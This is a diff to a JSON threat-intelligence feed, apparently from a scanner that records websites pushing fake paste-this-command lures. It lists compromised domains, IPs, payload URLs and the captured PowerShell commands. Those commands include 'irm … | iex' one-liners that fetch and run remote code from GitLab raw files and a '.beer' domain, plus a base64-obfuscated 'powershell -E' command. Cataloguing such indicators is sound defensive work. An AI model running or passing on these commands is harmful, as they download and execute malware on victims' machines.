@@ -1,5 +1,68 @@
 [
   {
+    "UrlDomain": "neallynninc.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "IP": [
+      "192.185.146.67"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
+    ],
+    "ReportId": "cmxpeh5f8005y0omlgftc0f1c",
+    "ScannedAt": "2026-12-16T00:36:36.224000+00:00"
+  },
+  {
+    "UrlDomain": "longtailad.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "162.159.137.9"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxpeh1mg004k0omlglex193p",
+    "ScannedAt": "2026-12-16T00:36:31.306000+00:00"
+  },
+  {
+    "UrlDomain": "der-kaiser-spricht.net",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/ef7c05542fd4ee11"
+    ],
+    "IP": [
+      "91.184.52.20"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29956356",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7461e8c0bb505b66188eb183e88b86881ea65d410314faf5",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/ef7c05542fd4ee11'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/ef7c05542fd4ee11"
+    ],
+    "ReportId": "cmxpegxor003t0omlqg4yek2r",
+    "ScannedAt": "2026-12-16T00:36:26.070000+00:00"
+  },
+  {
     "UrlDomain": "mut-haber.com.tr",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -5860,27 +5923,5 @@
     ],
     "ReportId": "cmxgw6lxv04400omlz0bn4amt",
     "ScannedAt": "2026-12-10T01:42:21.871000+00:00"
-  },
-  {
-    "UrlDomain": "jamibo.nl",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "193.141.3.67"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxgt2fkh00wd0omlel44qw6s",
-    "ScannedAt": "2026-12-10T00:15:08.189000+00:00"
   }
 ]
